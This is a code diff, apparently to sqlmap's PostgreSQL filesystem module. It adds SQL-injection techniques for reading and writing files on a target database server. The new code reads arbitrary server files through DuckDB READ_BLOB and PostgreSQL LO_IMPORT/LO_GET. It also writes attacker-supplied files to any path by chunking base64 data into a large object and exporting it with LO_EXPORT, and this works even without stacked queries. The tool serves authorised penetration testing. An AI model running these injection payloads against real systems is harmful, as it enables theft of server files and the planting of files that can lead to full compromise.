@@ -7,12 +7,17 @@ See the file 'LICENSE' for copying permission
 
 import os
 
+from lib.core.common import Backend
 from lib.core.common import getSafeExString
+from lib.core.common import isNoneValue
+from lib.core.common import isNullValue
 from lib.core.common import randomInt
 from lib.core.compat import xrange
 from lib.core.data import kb
 from lib.core.data import logger
 from lib.core.enums import CHARSET_TYPE
+from lib.core.enums import EXPECTED
+from lib.core.enums import FORK
 from lib.core.exception import SqlmapUnsupportedFeatureException
 from lib.core.settings import LOBLKSIZE
 from lib.request import inject
@@ -29,7 +34,7 @@ class Filesystem(GenericFilesystem):
         # NOTE: UDFs are needed only if PG_READ_BINARY_FILE() can't be used (e.g. PostgreSQL < 9.1), while not available for PostgreSQL > 12
         retVal = self.nonStackedReadFile(remoteFile)
 
-        if not retVal:
+        if not retVal and not Backend.isFork(FORK.DUCKDB):
             try:
                 self.initEnv()
                 retVal = self.udfEvalCmd(cmd=remoteFile, udfName="sys_fileread")
@@ -43,9 +48,63 @@ class Filesystem(GenericFilesystem):
             infoMsg = "fetching file: '%s'" % remoteFile
             logger.info(infoMsg)
 
+        if Backend.isFork(FORK.DUCKDB):
+            return inject.getValue("(SELECT HEX(content) FROM READ_BLOB('%s'))" % remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+
         # a superuser (or a member of the pg_read_server_files role on PostgreSQL >= 11) can read
         # files in-band via pg_read_binary_file(), so file reading does not require stacked queries
-        return inject.getValue("ENCODE(PG_READ_BINARY_FILE('%s'),'hex')" % remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+        retVal = inject.getValue("ENCODE(PG_READ_BINARY_FILE('%s'),'hex')" % remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+
+        if (isNoneValue(retVal) or isNullValue(retVal)) and not kb.bruteMode:
+            retVal = self._loQuery("ENCODE(LO_GET(%d),'hex')", remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+
+        return retVal
+
+    def _loEval(self, expression):
+        # NOTE: functions with a side effect, usable inside of any (e.g. boolean-based blind) injection. Subquery is there to run it only once
+        inject.getValue("(SELECT %s) IS NOT NULL" % expression, expected=EXPECTED.BOOL, charsetType=CHARSET_TYPE.BINARY, suppressOutput=True, expectingNone=True, resumeValue=False)
+
+    def _loQuery(self, query, remoteFile, **kwargs):
+        """
+        Runs a query on a remote file imported as a large object. That way (PostgreSQL >= 9.4)
+        there is no need for stacked queries, while (absolute) path can be anywhere (Note:
+        PG_READ_BINARY_FILE() is restricted to the data directory on PostgreSQL < 11)
+        """
+
+        oid = randomInt()
+        self._loEval("LO_IMPORT('%s',%d)" % (remoteFile, oid))
+
+        try:
+            return inject.getValue(query % oid, resumeValue=False, **kwargs)
+        finally:
+            self._loEval("LO_UNLINK(%d)" % oid)
+
+    def nonStackedWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
+        if Backend.isFork(FORK.DUCKDB):
+            errMsg = "on DuckDB it is not possible to write files without stacked queries"
+            raise SqlmapUnsupportedFeatureException(errMsg)
+
+        with open(localFile, "rb") as f:
+            content = f.read()
+
+        oid = randomInt()
+        chunkSize = 192
+
+        self._loEval("LO_CREATE(%d)" % oid)
+
+        try:
+            for offset in xrange(0, len(content), chunkSize):
+                chunk = self.fileContentEncode(content[offset:offset + chunkSize], "base64", True)[0]
+                self._loEval("LO_PUT(%d,%d,DECODE(%s,'base64'))" % (oid, offset, chunk))
+
+            debugMsg = "exporting the large object content to file '%s'" % remoteFile
+            logger.debug(debugMsg)
+
+            self._loEval("LO_EXPORT(%d,'%s')" % (oid, remoteFile))
+        finally:
+            self._loEval("LO_UNLINK(%d)" % oid)
+
+        return self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
     def unionWriteFile(self, localFile, remoteFile, fileType=None, forceCheck=False):
         errMsg = "PostgreSQL does not support file upload with UNION "
